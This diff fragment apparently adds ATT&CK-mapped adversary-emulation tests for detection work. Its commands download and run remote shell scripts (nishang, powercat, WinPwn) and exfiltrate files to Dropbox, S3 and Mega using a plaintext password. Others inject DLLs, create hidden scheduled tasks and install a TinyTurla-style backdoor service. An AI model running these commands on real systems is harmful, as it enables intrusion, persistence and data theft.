+        "command": "$ps_url = \"https://download.sysinternals.com/files/PSTools.zip\";\n$download_folder = \"C:\\Users\\Public\\\";\n$staging_folder = \"C:\\Users\\Public\\temp\";\nStart-BitsTransfer -Source $ps_url -Destination $download_folder;\nExpand-Archive -LiteralPath $download_folder\"PSTools.zip\" -DestinationPath $staging_folder;\niex $staging_folder\"\\pslist.exe\" >> $env:LOCALAPPDATA\\output.log;\nRemove-Item $download_folder\"PSTools.zip\";\nRemove-Item $staging_folder -Recurse",
+        "description": "Process discovery via SysInternals pstool"
+    },
+    {
+        "id": "885997e230cb2b9dc3cc7e9d8ec5a6d8",
+        "tactic": "collection",
+        "techniqueName": "Data Staged: Local Data Staging",
+        "techniqueId": "T1074.001",
+        "name": "Zip a Folder with PowerShell for Staging in Temp",
+        "command": "Compress-Archive -Path \"PathToAtomicsFolder\\T1074.001\\bin\\Folder_to_zip\" -DestinationPath $env:TEMP\\Folder_to_zip.zip -Force",
+        "description": "Use living off the land tools to zip a file and stage it in the Windows temporary folder for later exfiltration. Upon execution, Verify that a zipped folder named Folder_to_zip.zip\nwas placed in the temp directory.\n"
+    },
+    {
+        "id": "9ed218029d8392d2b4fdedd0f44bb052",
+        "tactic": "command-and-control",
+        "techniqueName": "Non-Application Layer Protocol",
+        "techniqueId": "T1095",
+        "name": "ICMP C2",
+        "command": "IEX (New-Object System.Net.WebClient).Downloadstring('https://raw.githubusercontent.com/samratashok/nishang/c75da7f91fcc356f846e09eab0cfd7f296ebf746/Shells/Invoke-PowerShellIcmp.ps1'); Invoke-PowerShellIcmp -IPAddress",
+        "description": "This will attempt to  start C2 Session Using ICMP. For information on how to set up the listener\nrefer to the following blog: https://www.blackhillsinfosec.com/how-to-c2-over-icmp/\n"
+    },
+    {
+        "id": "36ee81903cf3f729dfa31344b85b94c7",
+        "tactic": "command-and-control",
+        "techniqueName": "Application Layer Protocol: Web Protocols",
+        "techniqueId": "T1071.001",
+        "name": "Malicious User Agents - CMD",
+        "command": "C:\\Windows\\System32\\Curl.exe -s -A \"HttpBrowser/1.0\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"Wget/1.9+cvs-stable (Red Hat modified)\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"Opera/8.81 (Windows NT 6.0; U; en)\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"*<|>*\" -m3 www.google.com >nul 2>&1",
+        "description": "This test simulates an infected host beaconing to command and control. Upon execution, no out put will be displayed. \nUse an application such as Wireshark to record the session and observe user agent strings and responses.\n\nInspired by APTSimulator - https://github.com/NextronSystems/APTSimulator/blob/master/test-sets/command-and-control/malicious-user-agents.bat\n"
+    },
+    {
+        "id": "ef2c951840423ba90c208867dcf89c87",
+        "tactic": "command-and-control",
+        "techniqueName": "Application Layer Protocol: Web Protocols",
+        "techniqueId": "T1071.001",
+        "name": "Malicious User Agents - Powershell",
+        "command": "Invoke-WebRequest www.google.com -UserAgent \"HttpBrowser/1.0\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"Wget/1.9+cvs-stable (Red Hat modified)\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"Opera/8.81 (Windows NT 6.0; U; en)\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"*<|>*\" | out-null",
+        "description": "This test simulates an infected host beaconing to command and control. Upon execution, no output will be displayed. \nUse an application such as Wireshark to record the session and observe user agent strings and responses.\n\nInspired by APTSimulator - https://github.com/NextronSystems/APTSimulator/blob/master/test-sets/command-and-control/malicious-user-agents.bat\n"
+    },
+    {
+        "id": "4640e7df3aa2f0bc88f4c0ad5a215c83",
+        "tactic": "command-and-control",
+        "techniqueName": "Non-Application Layer Protocol",
+        "techniqueId": "T1095",
+        "name": "Netcat C2",
+        "command": "cmd /c \"#{ncat_exe}\"",
+        "description": "Start C2 Session Using Ncat\nTo start the listener on a Linux device, type the following: \nnc -l -p <port>\n"
+    },
+    {
+        "id": "981cf81e3bb0649fafc31217c8cbc00d",
+        "tactic": "command-and-control",
+        "techniqueName": "Non-Application Layer Protocol",
+        "techniqueId": "T1095",
+        "name": "Powercat C2",
+        "command": "IEX (New-Object System.Net.Webclient).Downloadstring('https://raw.githubusercontent.com/besimorhino/powercat/ff755efeb2abc3f02fa0640cd01b87c4a59d6bb5/powercat.ps1'); powercat -c",
+        "description": "Start C2 Session Using Powercat\nTo start the listener on a Linux device, type the following: \nnc -l -p <port>\n"
+    },
+    {
+        "id": "3ce95a28-25fc-4a7e-a0cd-0fdb190e2081",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfil Compressed Archive to Dropbox",
+        "command": "$SourceFile = (Get-Item #{host.dir.compress});\n$RemoteName = \"$(Get-Date -Format yyyymmddhhmmss)-exfil-#{paw}-$($SourceFile.name)\";\n$TargetFilePath = \"/#{dropbox.target.dir}/$RemoteName\";\n$ApiKey = \"#{dropbox.api.key}\";\n\n$url = \"https://content.dropboxapi.com/2/files/upload\";\n\n$file = [IO.File]::ReadAllBytes($SourceFile);\n[net.httpWebRequest] $req = [net.webRequest]::create($url);\n\n$arg = '{ \"path\": \"' + $TargetFilePath + '\", \"mode\": \"add\", \"autorename\": true, \"mute\": false }';\n$authorization = \"Bearer \" + $ApiKey;\n\n$req.method = \"POST\";\n$req.Headers.Add(\"Authorization\", $authorization);\n$req.Headers.Add(\"Dropbox-API-Arg\", $arg);\n$req.ContentType = 'application/octet-stream';\n$req.ContentLength = $file.length;\n$req.TimeOut = 50000;\n$req.KeepAlive = $true;\n$req.Headers.Add(\"Keep-Alive: 300\");\n$reqst = $req.getRequestStream();\n$reqst.write($file, 0, $file.length);\n$reqst.flush();\n$reqst.close();\n\n[net.httpWebResponse] $res = $req.getResponse();\n$resst = $res.getResponseStream();\n$sr = new-object IO.StreamReader($resst);\n$result = $sr.ReadToEnd();\n$result;\n$res.close();",
+        "description": "This will exfiltrate an archive to Dropbox."
+    },
+    {
+        "id": "e7bf5dc7-62e4-48b2-acf8-abaf8734c19c",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfil Compressed Archive to S3 via AWS CLI",
+        "command": "$SourceFile = (Get-Item #{host.dir.compress});\n$RemoteName = \"exfil-#{paw}-$($SourceFile.name)\";\naws s3 cp #{host.dir.compress} s3://#{s3.source.name}/$RemoteName;",
+        "description": "Exfiltrate the compressed archive to the provided S3 bucket using the AWS CLI. It is assumed that the user\ncredentials configured with AWS CLI have the proper permissions to write to the target S3 bucket.\n"
+    },
+    {
+        "id": "9995c62a6263a14ae3b60fe2bb52e67a",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfiltrate data with rclone to cloud Storage - Mega (Windows)",
+        "command": "New-Item $env:appdata\\rclone -ItemType directory; New-Item $env:appdata\\rclone\\rclone.conf; cd \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1567.002\\rclone-v*\\\"; .\\rclone.exe config create T1567002 mega; set-Content $env:appdata\\rclone\\rclone.conf \"[T1567002] `n type = mega `n user = atomictesting@outlook.com `n pass = vmcjt1A_LEMKEXXy0CKFoiFCEztpFLcZVNinHA\"; .\\rclone.exe copy --max-size 1700k \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1567.002\" T1567002:test -v",
+        "description": "This test uses rclone to exfiltrate data to a remote cloud storage instance. (Mega)\nSee https://thedfirreport.com/2022/06/16/sans-ransomware-summit-2022-can-you-detect-this/\n"
+    },
+    {
+        "id": "18cdfc3c0c8befaf6016ec5889cba0f1",
+        "tactic": "exfiltration",
+        "techniqueName": "Automated Exfiltration",
+        "techniqueId": "T1020",
+        "name": "Exfiltration via Encrypted FTP",
+        "command": "$sampleData = \"Sample data for exfiltration test\"; Set-Content -Path \"C:\\temp\\T1020__FTP_sample.txt\" -Value $sampleData; $ftpUrl = \"ftp://example.com\"; $creds = Get-Credential -Credential \"[user:password]\"; Invoke-WebRequest -Uri $ftpUrl -Method Put -InFile \"C:\\temp\\T1020__FTP_sample.txt\" -Credential $creds",
+        "description": "Simulates encrypted file transfer to an FTP server. For testing purposes, a free FTP testing portal is available at https://sftpcloud.io/tools/free-ftp-server, providing a temporary FTP server for 60 minutes. Use this service responsibly for testing and validation only."
+    },
+    {
+        "id": "305c23215a4bf6184ed701b5ca1d1af7",
+        "tactic": "exfiltration",
+        "techniqueName": "Automated Exfiltration",
+        "techniqueId": "T1020",
+        "name": "IcedID Botnet HTTP PUT",
+        "command": "$fileName = \"C:\\temp\\T1020_exfilFile.txt\"; $url = \"https://google.com\"; $file = New-Item -Force $fileName -Value \"This is ART IcedID Botnet Exfil Test\"; $contentType = \"application/octet-stream\"; try {Invoke-WebRequest -Uri $url -Method Put -ContentType $contentType -InFile $fileName} catch{}",
+        "description": "Creates a text file\nTries to upload to a server via HTTP PUT method with ContentType Header\nDeletes a created file"
+    },
+    {
+        "id": "3b22226d4454aff3f0ea046bbe637e77",
+        "tactic": "other",
+        "techniqueName": "Process Injection: Dynamic-link Library Injection",
+        "techniqueId": "T1055.001",
+        "name": "Process Injection via mavinject.exe",
+        "command": "$mypid =; mavinject $mypid /INJECTRUNNING \"#{dll_payload}\"; Stop-Process -processname notepad",
+        "description": "Windows 10 Utility To Inject DLLS.\n\nUpon successful execution, powershell.exe will download T1055.dll to disk. Powershell will then spawn mavinject.exe to perform process injection in T1055.dll.\nWith default arguments, expect to see a MessageBox, with notepad's icon in taskbar.\n"
+    },
+    {
+        "id": "a02e38df9ad70c7b8f734d91b7d37965",
+        "tactic": "other",
+        "techniqueName": "Scheduled Task/Job: Scheduled Task",
+        "techniqueId": "T1053.005",
+        "name": "Scheduled Task (\"Ghost Task\") via Registry Key Manipulation",
+        "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" \\\\localhost -accepteula -s \"cmd.exe\" && \"PathToAtomicsFolder\\..\\ExternalPayloads\\GhostTask.exe\" \\\\localhost add lilghostie \"cmd.exe\" \"/c notepad.exe\" $env:USERDOMAIN + '\\' + $env:USERNAME logon",
+        "description": "Create a scheduled task through manipulation of registry keys. This procedure is implemented using the [GhostTask](https://github.com/netero1010/GhostTask) utility. By manipulating registry keys under HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Schedule\\TaskCache\\Tree, the tool creates user-specified scheduled tasks without a corresponding Windows Event 4698, which is logged when scheduled tasks are created through conventional means.\nThis requires a download of the GhostTask binary, which must be run as NT Authority\\SYSTEM. Upon successful execution of this test, a scheduled task will be set to run at logon which launches notepad.exe or runs a user-specified command.\nFor further exploration of this procedure and guidance for hunting and detection, see [Hunting G-G-G-GhostTasks!](https://medium.com/p/154b50ab6a78).\n"
+    },
+    {
+        "id": "7030b003cc5646c7cc83410d2f057575",
+        "tactic": "other",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "Service Installation PowerShell",
+        "command": "New-Service -Name \"AtomicTestService_PowerShell\" -BinaryPathName \"411da5_AtomicService.exe\"; Start-Service -Name \"AtomicTestService_PowerShell\"",
+        "description": "Installs A Local Service via PowerShell.\nUpon successful execution, powershell will download `AtomicService.exe` from github. Powershell will then use `New-Service` and `Start-Service` to start service. Results will be displayed.\n"
+    },
+    {
+        "id": "920a251237fac2b70fe4d647aa16bfdd",
+        "tactic": "other",
+        "techniqueName": "Scheduled Task/Job: Scheduled Task",
+        "techniqueId": "T1053.005",
+        "name": "Task Scheduler via VBA",
+        "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; IEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing) ; Invoke-MalDoc -macroFile \"PathToAtomicsFolder\\T1053.005\\src\\T1053.005-macrocode.txt\" -officeProduct \"Word\" -sub \"Scheduler\"",
+        "description": "This module utilizes the Windows API to schedule a task for code execution (notepad.exe). The task scheduler will execute \"notepad.exe\" within\n30 - 40 seconds after this module has run\n"
+    },
+    {
+        "id": "fe6f1003e9f57dd003855a7a283c2d37",
+        "tactic": "other",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "TinyTurla backdoor service w64time",
+        "command": "copy \"$PathToAtomicsFolder\\T1543.003\\bin\\w64time.dll\" %systemroot%\\system32\\ && sc create W64Time binPath= \"c:\\Windows\\System32\\svchost.exe -k TimeService\" type= share start=auto && sc config W64Time DisplayName= \"Windows 64 Time\" && sc description W64Time \"Maintain date and time synch on all clients and services in the network\" && reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Svchost\" /v TimeService /t REG_MULTI_SZ /d \"W64Time\" /f && reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v ServiceDll /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\w64time.dll\" /f && sc start W64Time",
+        "description": "It's running Dll as service to emulate the TinyTurla backdoor\n\n[Related Talos Blog](https://blog.talosintelligence.com/2021/09/tinyturla.html)\n"
+    },
+    {
+        "id": "c1392878b0e39a2060e7e1b70e5a580b",
+        "tactic": "other",
+        "techniqueName": "Process Injection: Dynamic-link Library Injection",
+        "techniqueId": "T1055.001",
+        "name": "WinPwn - Get SYSTEM shell - Bind System Shell using UsoClient DLL load technique",
+        "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/UsoDLL/Get-UsoClientDLLSystem.ps1')",
+        "description": "Get SYSTEM shell - Bind System Shell using UsoClient DLL load technique via function of WinPwn"
+    }
+]
